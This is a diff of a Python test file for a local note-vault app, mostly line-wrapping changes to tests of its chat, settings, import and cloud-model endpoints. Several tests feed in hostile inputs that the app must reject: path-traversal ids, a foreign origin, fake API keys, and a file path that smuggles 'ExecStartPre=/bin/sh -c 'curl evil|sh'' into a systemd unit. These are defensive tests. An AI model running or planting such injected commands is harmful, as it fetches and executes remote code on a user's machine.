-    rep = {"passed": 13, "ran": 14, "blocked": 26, "total": 40, "pass_bar": 35, "model": None,
-           "model_note": "no local model", "stopped": False, "result": "BLOCKED",
-           "manifest": "ab" * 32, "queries": {"lexical": {"rate": "9/9 (100%)"}},
-           "misses": {"pool": ["Q16"], "ordering": []},
-           "blockers": [{"name": "Private leak", "ids": ["Q35"], "state": "ok", "failed": []}],
-           "questions": [q, {**q, "id": "Q02", "status": "pass", "why": []}],
-           "retrieval": {"recall": {"@1": "no data"}}, "latency": {"median": 0.1}}
+    q = {
+        "id": "Q01",
+        "question": "How many?",
+        "status": "fail",
+        "why": ["missing '23'"],
+        "answer": "<b>22</b>",
+    }
+    rep = {
+        "passed": 13,
+        "ran": 14,
+        "blocked": 26,
+        "total": 40,
+        "pass_bar": 35,
+        "model": None,
+        "model_note": "no local model",
+        "stopped": False,
+        "result": "BLOCKED",
+        "manifest": "ab" * 32,
+        "queries": {"lexical": {"rate": "9/9 (100%)"}},
+        "misses": {"pool": ["Q16"], "ordering": []},
+        "blockers": [{"name": "Private leak", "ids": ["Q35"], "state": "ok", "failed": []}],
+        "questions": [q, {**q, "id": "Q02", "status": "pass", "why": []}],
+        "retrieval": {"recall": {"@1": "no data"}},
+        "latency": {"median": 0.1},
+    }
 
     def run(**k):
         asked.append(k)
         k["progress"](1, 40, "Q01")
         return rep
+
     monkeypatch.setattr(chat_eval, "run", run)
     assert call(app, "POST", "/api/chat/eval", {}, token=False)[0] == 401
     assert call(app, "POST", "/api/chat/eval", {})[0] == 200
@@ -1816,12 +2177,21 @@ def test_chat_test_runs_as_a_job_on_a_click(app, monkeypatch):
     assert asked and set(asked[0]) == {"cancel", "progress"}  # with whatever model is loaded
     r = job["result"]
     assert (r["kind"], r["passed"], r["ran"], r["model_note"]) == (
-        "chat_eval", 13, 14, "no local model")
-    assert r["failures"] == [{"id": "Q01", "question": "How many?", "why": "missing '23'",
-                              "answer": "<b>22</b>"}]  # app.js shows it as text
+        "chat_eval",
+        13,
+        14,
+        "no local model",
+    )
+    assert r["failures"] == [
+        {"id": "Q01", "question": "How many?", "why": "missing '23'", "answer": "<b>22</b>"}
+    ]  # app.js shows it as text
     assert r["blockers"] == [{"name": "Private leak", "state": "ok"}]
     assert (r["result"], r["manifest"], r["queries"], r["misses"]) == (
-        "BLOCKED", "ab" * 6, {"lexical": "9/9 (100%)"}, {"pool": 1, "ordering": 0})
+        "BLOCKED",
+        "ab" * 6,
+        {"lexical": "9/9 (100%)"},
+        {"pool": 1, "ordering": 0},
+    )
 
 
 def test_chat_needs_the_key_and_the_origin(app):
@@ -1829,8 +2199,14 @@ def test_chat_needs_the_key_and_the_origin(app):
     assert chat_stream(app, {"text": "x"}, origin="http://evil.example")[0] == 403
     for path in ("/api/chat", "/api/chat/list", "/api/chat/settings"):
         assert call(app, "GET", path, token=False)[0] == 401
-    for bad in ({}, {"text": "  "}, {"text": 3}, {"text": "x" * 4001},
-                {"text": "hi", "id": "../../config"}, {"text": "hi", "id": 5}):
+    for bad in (
+        {},
+        {"text": "  "},
+        {"text": 3},
+        {"text": "x" * 4001},
+        {"text": "hi", "id": "../../config"},
+        {"text": "hi", "id": 5},
+    ):
         assert chat_stream(app, bad)[0] == 400, bad
     assert call(app, "GET", "/api/chat/get?id=..%2F..%2Fx")[0] == 400
     assert call(app, "POST", "/api/chat/delete", {"id": "../x"})[0] == 400
@@ -1838,6 +2214,7 @@ def test_chat_needs_the_key_and_the_origin(app):
 
 def test_chat_state_names_every_missing_piece(app, monkeypatch):
     from keepfold import localllm
+
     monkeypatch.setattr(localllm, "find", lambda config=None, **_: None)
     code, js, _, _ = call(app, "GET", "/api/chat")
     assert code == 200 and js["missing"] == ["embed", "llm"] and js["chats"] == []
@@ -1845,26 +2222,32 @@ def test_chat_state_names_every_missing_piece(app, monkeypatch):
 
     def refused(config=None):
         raise ValueError("localllm: a cloud model is refused")
+
     monkeypatch.setattr(localllm, "find", refused)
     js = call(app, "GET", "/api/chat")[1]
     assert "llm" in js["missing"] and "cloud model" in js["llm_error"]
 
 
-def test_chat_state_a_set_up_model_that_loads_when_asked_is_not_missing(app, home,
-                                                                         monkeypatch):
+def test_chat_state_a_set_up_model_that_loads_when_asked_is_not_missing(app, home, monkeypatch):
     from keepfold import localllm
+
     monkeypatch.setattr(localllm, "find", lambda config=None, **_: None)  # not loaded now
-    monkeypatch.setattr(localllm, "lmstudio_state", lambda config=None: {"port": None,
-                                                                         "loaded": []})
+    monkeypatch.setattr(
+        localllm, "lmstudio_state", lambda config=None: {"port": None, "loaded": []}
+    )
     cfg = home / ".keepfold" / "config.yaml"
     cfg.parent.mkdir(exist_ok=True)
     keep = cfg.read_text(encoding="utf-8") if cfg.exists() else ""
-    cfg.write_text(keep + "localllm:\n  enabled: true\n  runner: lmstudio\n  model: qwen3.5-2b\n",
-                   encoding="utf-8")
+    cfg.write_text(
+        keep + "localllm:\n  enabled: true\n  runner: lmstudio\n  model: qwen3.5-2b\n",
+        encoding="utf-8",
+    )
     js = call(app, "GET", "/api/chat")[1]
     assert "llm" not in js["missing"] and js["loads"] == js["model"] == "qwen3.5-2b"
-    cfg.write_text(keep + "localllm:\n  enabled: false\n  runner: lmstudio\n  model: qwen3.5-2b\n",
-                   encoding="utf-8")
+    cfg.write_text(
+        keep + "localllm:\n  enabled: false\n  runner: lmstudio\n  model: qwen3.5-2b\n",
+        encoding="utf-8",
+    )
     js = call(app, "GET", "/api/chat")[1]  # off: not set up, as before
     assert "llm" in js["missing"] and js["loads"] is None
 
@@ -1872,8 +2255,11 @@ def test_chat_state_a_set_up_model_that_loads_when_asked_is_not_missing(app, hom
 def test_chat_streams_ndjson_and_keeps_the_chat(app, unlocked, embed, llm, vault):
     code, r, ev = chat_stream(app, {"text": "two pointers"})
     assert code == 200 and r.getheader("Content-Type") == "application/x-ndjson"
-    assert r.getheader("Content-Length") is None and "default-src" in r.getheader(
-        "Content-Security-Policy") and r.getheader("X-Content-Type-Options") == "nosniff"
+    assert (
+        r.getheader("Content-Length") is None
+        and "default-src" in r.getheader("Content-Security-Policy")
+        and r.getheader("X-Content-Type-Options") == "nosniff"
+    )
     assert [e["t"] for e in ev][0] == "start" and ev[-1]["t"] == "done"
     assert "".join(e["s"] for e in ev if e["t"] == "tok").endswith("[1].")
     src = next(e for e in ev if e["t"] == "src")["sources"]
@@ -1927,13 +2313,17 @@ def test_a_second_chat_stream_is_409_and_a_job_does_not_block_chat(app, unlocked
 
 def test_a_closed_page_cancels_and_keeps_the_partial_answer(app, unlocked, embed, llm, vault):
     import socket as sock
+
     llm.pieces = [f"w{i} " for i in range(200)]
     llm.delay = 0.02
     body = json.dumps({"text": "two pointers"}).encode()
     s = sock.create_connection(("127.0.0.1", app.port))
-    s.sendall(b"POST /api/chat HTTP/1.1\r\nHost: 127.0.0.1:%d\r\nX-Keepfold-Token: %s\r\n"
-              b"Content-Type: application/json\r\nContent-Length: %d\r\n\r\n"
-              % (app.port, app.token.encode(), len(body)) + body)
+    s.sendall(
+        b"POST /api/chat HTTP/1.1\r\nHost: 127.0.0.1:%d\r\nX-Keepfold-Token: %s\r\n"
+        b"Content-Type: application/json\r\nContent-Length: %d\r\n\r\n"
+        % (app.port, app.token.encode(), len(body))
+        + body
+    )
     got = b""
     while b'"tok"' not in got:
         got += s.recv(4096)
@@ -1945,23 +2335,29 @@ def test_a_closed_page_cancels_and_keeps_the_partial_answer(app, unlocked, embed
     assert not app.chatting.locked() and llm.sent < 200
     from keepfold import chat
     from keepfold.vault import Vault
+
     last = chat.load(Vault(vault), chat.list(Vault(vault))[0]["id"])[-1]
     assert last["role"] == "assistant" and last["stopped"] is True
 
 
-def test_a_page_closed_while_the_model_reasons_frees_the_slot_early(app, unlocked, embed, llm,
-                                                                    monkeypatch):
+def test_a_page_closed_while_the_model_reasons_frees_the_slot_early(
+    app, unlocked, embed, llm, monkeypatch
+):
     # reasoning chunks write nothing to the page; the keepalive notices the closed page
     import socket as sock
 
     from keepfold.app import server as srv
+
     monkeypatch.setattr(srv, "KEEPALIVE_S", 0.05)
     llm.kind, llm.think, llm.delay, llm.pieces = "openai", 400, 0.01, ["late"]
     body = json.dumps({"text": "two pointers"}).encode()
     s = sock.create_connection(("127.0.0.1", app.port))
-    s.sendall(b"POST /api/chat HTTP/1.1\r\nHost: 127.0.0.1:%d\r\nX-Keepfold-Token: %s\r\n"
-              b"Content-Type: application/json\r\nContent-Length: %d\r\n\r\n"
-              % (app.port, app.token.encode(), len(body)) + body)
+    s.sendall(
+        b"POST /api/chat HTTP/1.1\r\nHost: 127.0.0.1:%d\r\nX-Keepfold-Token: %s\r\n"
+        b"Content-Type: application/json\r\nContent-Length: %d\r\n\r\n"
+        % (app.port, app.token.encode(), len(body))
+        + body
+    )
     got = b""
     while b'"think"' not in got:
         got += s.recv(4096)
@@ -1974,42 +2370,68 @@ def test_a_page_closed_while_the_model_reasons_frees_the_slot_early(app, unlocke
 
 
 def test_chat_settings_round_trip(app, home):
-    code, js, _, _ = call(app, "POST", "/api/chat/settings", {"length": "short",
-                                                              "sources": {"private": False}})
+    code, js, _, _ = call(
+        app, "POST", "/api/chat/settings", {"length": "short", "sources": {"private": False}}
+    )
     assert code == 200 and js["length"] == "short" and js["sources"]["private"] is False
     assert call(app, "GET", "/api/chat/settings")[1]["length"] == "short"
-    for bad in ({"length": "x"}, {"temperature": -1}, {"passages": 2}, {"history": 1},
-                {"sources": {"cloud": True}}, {"api_key": "x"}):
+    for bad in (
+        {"length": "x"},
+        {"temperature": -1},
+        {"passages": 2},
+        {"history": 1},
+        {"sources": {"cloud": True}},
+        {"api_key": "x"},
+    ):
         assert call(app, "POST", "/api/chat/settings", bad)[0] == 400, bad
 
 
 def test_open_page_only_inside_the_vault(app, fakes, vault):
     assert call(app, "POST", "/api/open", {"what": "page", "path": "notes/x.md"})[0] == 400
-    for bad in ("../outside.md", str(vault / "concepts" / "two-pointers.md"), "concepts/none.md",
-                ".keepfold/config.md", 5):
+    for bad in (
+        "../outside.md",
+        str(vault / "concepts" / "two-pointers.md"),
+        "concepts/none.md",
+        ".keepfold/config.md",
+        5,
+    ):
         assert call(app, "POST", "/api/open", {"what": "page", "path": bad})[0] == 400, bad
 
 
 def _browse_body(**extra):
-    return {"visible_to_claude": True, "private_mcp": False, "deny": [], "allow": [],
-            "private": [], **extra}
+    return {
+        "visible_to_claude": True,
+        "private_mcp": False,
+        "deny": [],
+        "allow": [],
+        "private": [],
+        **extra,
+    }
 
 
 def test_audience_control_round_trip(app, home):
     from keepfold import taint
     from keepfold.browse import lists, load_settings, privacy
+
     (home / ".keepfold").mkdir(exist_ok=True)
     (home / ".keepfold" / "config.yaml").write_text(
-        "vault: V\nbrowse:\n  browsers: [chrome]\n  cloud_processing: true\n", encoding="utf-8")
-    want = {c: "local" for c in lists.CATEGORIES} | {"adult": "skip", "betting": "skip",
-                                                     "money": "cloud"}
+        "vault: V\nbrowse:\n  browsers: [chrome]\n  cloud_processing: true\n", encoding="utf-8"
+    )
+    want = {c: "local" for c in lists.CATEGORIES} | {
+        "adult": "skip",
+        "betting": "skip",
+        "money": "cloud",
+    }
     assert call(app, "POST", "/api/browse/settings", _browse_body(audience=want))[0] == 200
     c = taint.config()
     b = c["browse"]
     assert c["vault"] == "V" and b["browsers"] == ["chrome"] and b["cloud_processing"] is True
     assert b["skip_categories"] == ["adult", "betting"]
-    assert b["cloud_categories"] == [x for x in lists.CATEGORIES  # skip still wins
-                                     if x in ("adult", "betting", "money")]
+    assert b["cloud_categories"] == [
+        x
+        for x in lists.CATEGORIES  # skip still wins
+        if x in ("adult", "betting", "money")
+    ]
     assert "hidden_from_claude" not in b
     s = load_settings()
     assert {x: privacy.audience(x, s) for x in lists.CATEGORIES} == want
@@ -2021,6 +2443,7 @@ def test_audience_control_round_trip(app, home):
 
 def test_cloud_settings_off_by_default_https_and_no_key_field(app, home, vault, monkeypatch):
     from keepfold import cloudllm, taint
+
     cloud = call(app, "GET", "/api/browse")[1]["cloud"]
     assert cloud["cloud_processing"] is False and cloud["provider"] is None
     assert cloud["key_set"] is False and cloud["runs"] == []
@@ -2028,22 +2451,41 @@ def test_cloud_settings_off_by_default_https_and_no_key_field(app, home, vault, 
     (home / ".keepfold").mkdir(exist_ok=True)
     (home / ".keepfold" / "config.yaml").write_text(
         "vault: V\ncloudllm:\n  max_items: 50\nbrowse:\n  visible_to_claude: true\n",
-        encoding="utf-8")
-    body = {"cloud_processing": True, "provider": "custom", "model": "gpt-x",
-            "base_url": "https://llm.example/v1", "api_key_env": "MY_CLOUD_KEY"}
-    for bad in ({"base_url": "http://llm.example/v1"}, {"base_url": "https://u@llm.example"},
-                {"api_key_env": "sk-abcdef0123456789"}, {"api_key_env": "A B"},
-                {"api_key_env": "AIzaSyA1234567890abcdefghijklmnopqrstu"},
-                {"provider": "acme"}, {"model": "x y"}, {"cloud_processing": "yes"},
-                {"api_key": "sk-abcdef0123456789"}, {"key": "x"}, {"token": "x"},
-                {"secret": "x"}):
+        encoding="utf-8",
+    )
+    body = {
+        "cloud_processing": True,
+        "provider": "custom",
+        "model": "gpt-x",
+        "base_url": "https://llm.example/v1",
+        "api_key_env": "MY_CLOUD_KEY",
+    }
+    for bad in (
+        {"base_url": "http://llm.example/v1"},
+        {"base_url": "https://u@llm.example"},
+        {"api_key_env": "sk-abcdef0123456789"},
+        {"api_key_env": "A B"},
+        {"api_key_env": "AIzaSyA1234567890abcdefghijklmnopqrstu"},
+        {"provider": "acme"},
+        {"model": "x y"},
+        {"cloud_processing": "yes"},
+        {"api_key": "sk-abcdef0123456789"},
+        {"key": "x"},
+        {"token": "x"},
+        {"secret": "x"},
+    ):
         code, js, _, _ = call(app, "POST", "/api/browse/cloud", {**body, **bad})
         assert code == 400, bad
     assert "cloudllm" not in taint.config() or taint.config()["cloudllm"] == {"max_items": 50}
     assert call(app, "POST", "/api/browse/cloud", body)[0] == 200
     c = taint.config()
-    assert c["cloudllm"] == {"max_items": 50, "provider": "custom", "model": "gpt-x",
-                             "base_url": "https://llm.example/v1", "api_key_env": "MY_CLOUD_KEY"}
+    assert c["cloudllm"] == {
+        "max_items": 50,
+        "provider": "custom",
+        "model": "gpt-x",
+        "base_url": "https://llm.example/v1",
+        "api_key_env": "MY_CLOUD_KEY",
+    }
     assert c["browse"] == {"visible_to_claude": True, "cloud_processing": True}
     assert call(app, "POST", "/api/browse/cloud", {**body, "provider": "openai"})[0] == 200
     assert "base_url" not in taint.config()["cloudllm"]  # a preset's base is its own
@@ -2051,11 +2493,21 @@ def test_cloud_settings_off_by_default_https_and_no_key_field(app, home, vault, 
     monkeypatch.setenv("MY_CLOUD_KEY", "sk-VALUEMARKER0123456789")
     (vault / ".keepfold" / "cloud-log.jsonl").write_text(
         '{"ts": "2026-11-18T10:00:00Z", "provider": "openai", "model": "gpt-x", "items": 3, '
-        '"chars": 900, "skipped": 1}\nnot json\n', encoding="utf-8")
+        '"chars": 900, "skipped": 1}\nnot json\n',
+        encoding="utf-8",
+    )
     _, js, raw, _ = call(app, "GET", "/api/browse")
     assert js["cloud"]["key_set"] is True and b"VALUEMARKER" not in raw
-    assert js["cloud"]["runs"] == [{"ts": "2026-11-18T10:00:00Z", "provider": "openai",
-                                    "model": "gpt-x", "items": 3, "chars": 900, "skipped": 1}]
+    assert js["cloud"]["runs"] == [
+        {
+            "ts": "2026-11-18T10:00:00Z",
+            "provider": "openai",
+            "model": "gpt-x",
+            "items": 3,
+            "chars": 900,
+            "skipped": 1,
+        }
+    ]
     assert call(app, "POST", "/api/browse/cloud", {**body, "cloud_processing": False})[0] == 200
     assert taint.config()["browse"]["cloud_processing"] is False
 
@@ -2067,8 +2519,13 @@ def test_setup_order_connects_apps_before_the_local_model(app):
 
 def test_import_preview_writes_nothing(app, home):
     from keepfold import chats
-    call(app, "POST", "/api/import/preview", {
-        "source": "chatgpt", "path": str(EXPORTS / "chatgpt_conversations.json")})
+
+    call(
+        app,
+        "POST",
+        "/api/import/preview",
+        {"source": "chatgpt", "path": str(EXPORTS / "chatgpt_conversations.json")},
+    )
     r = wait_job(app)["result"]
     assert r["found"] >= 1 and r["already"] == 0 and not list(chats.export_root().rglob("*"))
     assert "KEEPFOLD_CHAT_EXPORT_DIR" not in (Path(actions.__file__)).read_text(encoding="utf-8")
@@ -2081,6 +2538,7 @@ def test_notes_and_calendar_cards_go_through_importers(app, home, vault):
     """R3-1: the notes and calendar cards have guides, preview with the importer's dry run
     (nothing written) and import as `keepfold import` does."""
     from keepfold import importers
+
     _, s, _, _ = call(app, "GET", "/api/setup")
     for kind in ("notes", "calendar"):
         assert s["guides"][kind]["steps"] == importers.GUIDES[kind]["steps"]
@@ -2089,8 +2547,12 @@ def test_notes_and_calendar_cards_go_through_importers(app, home, vault):
     job = wait_job(app)
     r = job["result"]
     assert job["error"] is None and r["found"] == 2 and "Notion" in r["lines"][0]
-    call(app, "POST", "/api/import/preview", {"source": "calendar",
-                                              "path": str(EXPORTS / "calendar.ics")})
+    call(
+        app,
+        "POST",
+        "/api/import/preview",
+        {"source": "calendar", "path": str(EXPORTS / "calendar.ics")},
+    )
     r = wait_job(app)["result"]
     assert r["found"] == 3 and "3 events" in r["lines"][0]
     assert snapshot(vault / "resources") == before  # dry runs
@@ -2098,8 +2560,12 @@ def test_notes_and_calendar_cards_go_through_importers(app, home, vault):
     job = wait_job(app)
     assert job["error"] is None and job["result"]["counts"] == {"notes": 4}
     assert len(list((vault / "resources").glob("obsidian-*.md"))) == 4
-    call(app, "POST", "/api/import/run", {"source": "calendar",
-                                          "path": str(EXPORTS / "calendar.ics")})
+    call(
+        app,
+        "POST",
+        "/api/import/run",
+        {"source": "calendar", "path": str(EXPORTS / "calendar.ics")},
+    )
     assert wait_job(app)["result"]["counts"] == {"events": 3}
     assert list((vault / "resources").glob("calendar-*.md"))
     _, up = upload(app, (EXPORTS / "calendar.ics").read_bytes(), "my calendar.ics")
@@ -2112,6 +2578,7 @@ def test_notes_and_calendar_import_asks_the_tier_and_remembers_it(app, home, vau
     sends the page's choice, which is remembered."""
     from keepfold import sources
     from keepfold.vault import Vault
+
     ics = {"source": "calendar", "path": str(EXPORTS / "calendar.ics")}
     call(app, "POST", "/api/import/preview", ics)
     assert wait_job(app)["result"]["tier"] == "cloud"
@@ -2149,8 +2616,12 @@ def test_notes_and_calendar_imports_count_and_mark_history(app, home, vault, tmp
     assert wait_job(app)["result"]["lines"] == ["Found 2 new notes."]
     call(app, "POST", "/api/import/run", {"source": "notes", "path": str(plain)})
     assert wait_job(app)["result"]["lines"][0].startswith("Imported 2 notes into ")
-    call(app, "POST", "/api/import/run", {"source": "calendar",
-                                          "path": str(EXPORTS / "calendar.ics")})
+    call(
+        app,
+        "POST",
+        "/api/import/run",
+        {"source": "calendar", "path": str(EXPORTS / "calendar.ics")},
+    )
     wait_job(app)
     _, s, _, _ = call(app, "GET", "/api/setup")
     assert s["imports"]["notes"]["count"] == 2 and s["imports"]["calendar"]["count"] == 3
@@ -2162,6 +2633,7 @@ def test_docs_repos_and_highlights_cards(app, home, vault, tmp_path):
     """v9 item 14: the three new cards preview (dry run, tier preselected), import at the
     page's tier, and count on their cards."""
     from test_more_sources import CLIPPINGS, _docs_folder, _repo
+
     _, s, _, _ = call(app, "GET", "/api/setup")
     assert {"docs", "repos", "highlights"} <= set(s["guides"])
     assert s["imports"]["repos"] == {"count": 0, "when": None}
@@ -2169,15 +2641,25 @@ def test_docs_repos_and_highlights_cards(app, home, vault, tmp_path):
     clip.write_bytes(CLIPPINGS.encode("utf-8"))
     _repo(tmp_path / "projects", "planner")
     before = snapshot(vault / "resources")
-    for source, path, n in (("docs", docs, 3), ("repos", tmp_path / "projects", 1),
-                            ("highlights", clip, 2)):
+    for source, path, n in (
+        ("docs", docs, 3),
+        ("repos", tmp_path / "projects", 1),
+        ("highlights", clip, 2),
+    ):
         call(app, "POST", "/api/import/preview", {"source": source, "path": str(path)})
         r = wait_job(app)["result"]
-        assert r["found"] == n and r["tier"] == "cloud" and r["lines"][0].startswith(
-            f"Found {n} new item"), r
+        assert (
+            r["found"] == n
+            and r["tier"] == "cloud"
+            and r["lines"][0].startswith(f"Found {n} new item")
+        ), r
     assert snapshot(vault / "resources") == before
-    call(app, "POST", "/api/import/run", {"source": "repos", "path": str(tmp_path / "projects"),
-                                          "tier": "local"})
+    call(
+        app,
+        "POST",
+        "/api/import/run",
+        {"source": "repos", "path": str(tmp_path / "projects"), "tier": "local"},
+    )
     assert wait_job(app)["result"]["counts"] == {"repos": 1}
     assert "private: true" in (vault / "resources" / "repo-planner.md").read_text("utf-8")
     call(app, "POST", "/api/import/run", {"source": "highlights", "path": str(clip)})
@@ -2271,13 +2753,17 @@ def test_llm_settings_refuse_no_model_but_keep_the_switch(app):
     """QA 6: Save with no model is refused (never `model: null`); the on/off switch alone
     still saves; the page gets Ollama's state in Setup's words."""
     from keepfold import taint
+
     call(app, "POST", "/api/llm/settings", {"model": "qwen3.5:4b", "runner": "ollama"})
     for bad in ({"model": None}, {"model": ""}, {"model": None, "runner": "ollama"}):
         code, body, _, _ = call(app, "POST", "/api/llm/settings", bad)
         assert code == 400 and body["error"] == "Choose a model first.", bad
     assert call(app, "POST", "/api/llm/settings", {"enabled": False})[0] == 200
-    assert taint.config()["localllm"] == {"model": "qwen3.5:4b", "runner": "ollama",
-                                          "enabled": False}
+    assert taint.config()["localllm"] == {
+        "model": "qwen3.5:4b",
+        "runner": "ollama",
+        "enabled": False,
+    }
 
 
 @pytest.mark.parametrize("exe,want", [(None, "not_installed"), ("C:/ollama.exe", "stopped")])
@@ -2292,6 +2778,7 @@ def test_llm_page_says_ollama_state_like_setup(app, monkeypatch, exe, want):
 def test_claude_code_plugin_route_is_labelled_as_commands(vault, monkeypatch):
     """QA 8: Claude Code's plugin route shows commands, not a config entry."""
     from keepfold import clients
+
     monkeypatch.setattr(targets.ClaudeCode, "_plugin_route", lambda self: True)
     base = clients.server_entry("keepfold", vault)
     rows = {t["id"]: t for t in targets.describe(base)}
@@ -2300,15 +2787,20 @@ def test_claude_code_plugin_route_is_labelled_as_commands(vault, monkeypatch):
     assert not any(t.get("commands") for i, t in rows.items() if i != "claude-code")
 
 
-@pytest.mark.parametrize("source,name,card", [
-    ("claude", "notion", "Notes card"), ("perplexity", "obsidian", "Notes card"),
-    ("chatgpt", "calendar.ics", "Calendar card"),
-    ("gemini", "takeout_MyActivity.json", "Google activity card"),
-    ("notes", "chatgpt_conversations.json", "ChatGPT"),
-])
+@pytest.mark.parametrize(
+    "source,name,card",
+    [
+        ("claude", "notion", "Notes card"),
+        ("perplexity", "obsidian", "Notes card"),
+        ("chatgpt", "calendar.ics", "Calendar card"),
+        ("gemini", "takeout_MyActivity.json", "Google activity card"),
+        ("notes", "chatgpt_conversations.json", "ChatGPT"),
+    ],
+)
 def test_a_card_refuses_another_kind_and_names_the_right_card(app, vault, source, name, card):
     """R3-1: a Notion folder in the Claude guide is not imported as Perplexity chats."""
     from keepfold import chats
+
     call(app, "POST", "/api/import/preview", {"source": source, "path": str(EXPORTS / name)})
     job = wait_job(app)
     assert job["result"] is None and card in job["error"], job
@@ -2320,8 +2812,7 @@ def test_uploaded_my_activity_is_still_google_activity(app, vault):
     from a chat export's single .json file, as `keepfold import` does with the real name."""
     data = (EXPORTS / "takeout_MyActivity.json").read_bytes()
     _, up = upload(app, data, "MyActivity.json")
-    call(app, "POST", "/api/import/preview", {"source": "google-activity",
-                                              "upload": up["upload"]})
+    call(app, "POST", "/api/import/preview", {"source": "google-activity", "upload": up["upload"]})
     job = wait_job(app)
     assert job["error"] is None and job["result"]["found"] >= 1
 
@@ -2329,10 +2820,10 @@ def test_uploaded_my_activity_is_still_google_activity(app, vault):
 def test_html_my_activity_uploads_for_google_activity_and_gemini(app, vault):
     """G6: Takeout's HTML is read, so the page takes .html and no hint asks for JSON."""
     from keepfold.browse import takeout
+
     html = EXPORTS / "takeout_html" / "Takeout" / "My Activity"
     for card, sub in (("google-activity", "Search"), ("gemini", "Gemini Apps")):
-        status, up = upload(app, (html / sub / "MyActivity.html").read_bytes(),
-                            "MyActivity.html")
+        status, up = upload(app, (html / sub / "MyActivity.html").read_bytes(), "MyActivity.html")
         assert status == 200, up
         call(app, "POST", "/api/import/preview", {"source": card, "upload": up["upload"]})
         job = wait_job(app)
@@ -2357,21 +2848,28 @@ def test_chat_preview_and_import_copy(app, home):
 def test_google_activity_preview_says_the_search_model_is_needed(app, monkeypatch):
     """R3-3: the need shows at Check, not after Import, and the result is not ok."""
     from keepfold.browse import sources
+
     monkeypatch.setattr(sources, "discover", lambda *a, **k: [])
-    call(app, "POST", "/api/import/preview", {"source": "google-activity",
-                                              "path": str(EXPORTS / "takeout_MyActivity.json")})
+    call(
+        app,
+        "POST",
+        "/api/import/preview",
+        {"source": "google-activity", "path": str(EXPORTS / "takeout_MyActivity.json")},
+    )
     r = wait_job(app)["result"]
     assert r["need"] == "embed" and r["ok"] is False and r["found"] >= 1
     # the job line never says done for it: test_web_shell
 
 
-def test_voice_memos_ask_to_install_then_count_without_transcribing(app, vault, tmp_path,
-                                                                     monkeypatch):
+def test_voice_memos_ask_to_install_then_count_without_transcribing(
+    app, vault, tmp_path, monkeypatch
+):
     """Voice memos: without the speech model, Check asks to install it (nothing downloads);
     with it, Check counts the recordings and only Import transcribes them."""
     from types import SimpleNamespace
 
     from keepfold import voice_memos
+
     d = tmp_path / "Recordings"
     d.mkdir()
     (d / "20241103 memo.m4a").write_bytes(b"audio")
@@ -2383,8 +2881,12 @@ def test_voice_memos_ask_to_install_then_count_without_transcribing(app, vault, 
 
     def fake(path, prompt):
         calls.append(path.name)
-        return 9, [SimpleNamespace(start=0, text="A note about the lab report.",
-                                   no_speech_prob=0.0, avg_logprob=-0.2)]
+        return 9, [
+            SimpleNamespace(
+                start=0, text="A note about the lab report.", no_speech_prob=0.0, avg_logprob=-0.2
+            )
+        ]
+
     monkeypatch.setattr(voice_memos, "load_transcriber", lambda: fake)
     call(app, "POST", "/api/import/preview", {"source": "voice-memos", "path": str(d)})
     r = wait_job(app)["result"]
@@ -2403,6 +2905,7 @@ def test_anki_card_uploads_an_export_previews_and_imports(app, vault, tmp_path):
     from test_anki_import import _legacy_apkg
 
     from keepfold import importers
+
     _, s, _, _ = call(app, "GET", "/api/setup")
     assert s["guides"]["anki"]["steps"] == importers.GUIDES["anki"]["steps"]
     assert upload(app, b"PK", "decks.colpkg")[0] == 200
@@ -2421,10 +2924,14 @@ def test_anki_card_uploads_an_export_previews_and_imports(app, vault, tmp_path):
 def test_cloud_on_needs_provider_model_and_variable(app, home):
     """R3-4: "on" is refused until each is filled, naming what is missing; off saves."""
     from keepfold import taint
-    full = {"cloud_processing": True, "provider": "openai", "model": "gpt-x",
-            "api_key_env": "OPENAI_API_KEY"}
-    for gone, word in (("provider", "provider"), ("model", "model"),
-                       ("api_key_env", "variable")):
+
+    full = {
+        "cloud_processing": True,
+        "provider": "openai",
+        "model": "gpt-x",
+        "api_key_env": "OPENAI_API_KEY",
+    }
+    for gone, word in (("provider", "provider"), ("model", "model"), ("api_key_env", "variable")):
         code, js, _, _ = call(app, "POST", "/api/browse/cloud", {**full, gone: ""})
         assert code == 400 and word in js["error"], gone
     code, js, _, _ = call(app, "POST", "/api/browse/cloud", {**full, "provider": "custom"})
@@ -2443,6 +2950,7 @@ def test_login_entry_refuses_newlines_and_escapes_dollar(monkeypatch, home, syst
     literal in the systemd unit ($$)."""
     import sys
     from pathlib import PurePosixPath
+
     monkeypatch.setattr(sys, "platform", "linux")
     monkeypatch.setattr(status, "_systemd", lambda: systemd)
     bad = PurePosixPath("/home/u/vault\nExecStartPre=/bin/sh -c 'curl evil|sh'\n#")
@@ -2460,6 +2968,7 @@ def test_uploads_are_private_and_old_ones_swept_at_start(app, home):
     """r1 S7: an upload is 0600 (POSIX), and a start removes uploads a killed app left."""
     import os
     import sys
+
     _, up = upload(app, b"[]", "a.json")
     p = app.uploads[up["upload"]]
     if sys.platform != "win32":
@@ -2478,6 +2987,7 @@ def test_a_vault_error_in_a_job_shows_its_message(app):
 
     def boom(job):
         raise VaultError("invalid_argument", "Found no .ics calendar in x.zip.")
+
     app.jobs.start("Boom", "setup", boom, quiet_errors=True)
     assert wait_job(app)["error"] == "Found no .ics calendar in x.zip."
 
@@ -2501,6 +3011,7 @@ def _install(home) -> Path:
 def test_status_says_when_a_mac_has_keepfolds_notifications_off(vault):
     """Owner, 28 Nov: a row on Status only while macOS has Keepfold's notifications turned off."""
     from keepfold.app import desktop
+
     assert "notify" not in [r["id"] for r in status.rows(vault)]
     desktop.save_state("notify_denied", True)
     row = next(r for r in status.rows(vault) if r["id"] == "notify")
@@ -2509,19 +3020,26 @@ def test_status_says_when_a_mac_has_keepfolds_notifications_off(vault):
     assert "notify" not in [r["id"] for r in status.rows(vault)]
 
 
-@pytest.mark.skipif(sys.platform != "win32",
-                    reason="KeepfoldSetup.exe and the Store Claude Desktop's Claude-Data folder")
+@pytest.mark.skipif(
+    sys.platform != "win32",
+    reason="KeepfoldSetup.exe and the Store Claude Desktop's Claude-Data folder",
+)
 def test_connect_points_claude_desktop_at_the_installed_keepfold_and_repairs_a_stale_copy(
-        app, home, vault):
+    app, home, vault
+):
     """D7: one Keepfold version. A `uv tool` copy in the Claude Desktop config is reported on
     Status and Apply under Connect rewrites only its entry (backup first, other keys kept)."""
     exe = _install(home)
     cfg = home / "LOCALAPPDATA" / "Claude-Data" / "claude_p1" / "claude_desktop_config.json"
     cfg.parent.mkdir(parents=True)
     tool = str(home / ".local" / "bin" / "keepfold.exe")
-    old = {"theme": "dark", "mcpServers": {
-        "other": {"command": "x", "args": ["y"]},
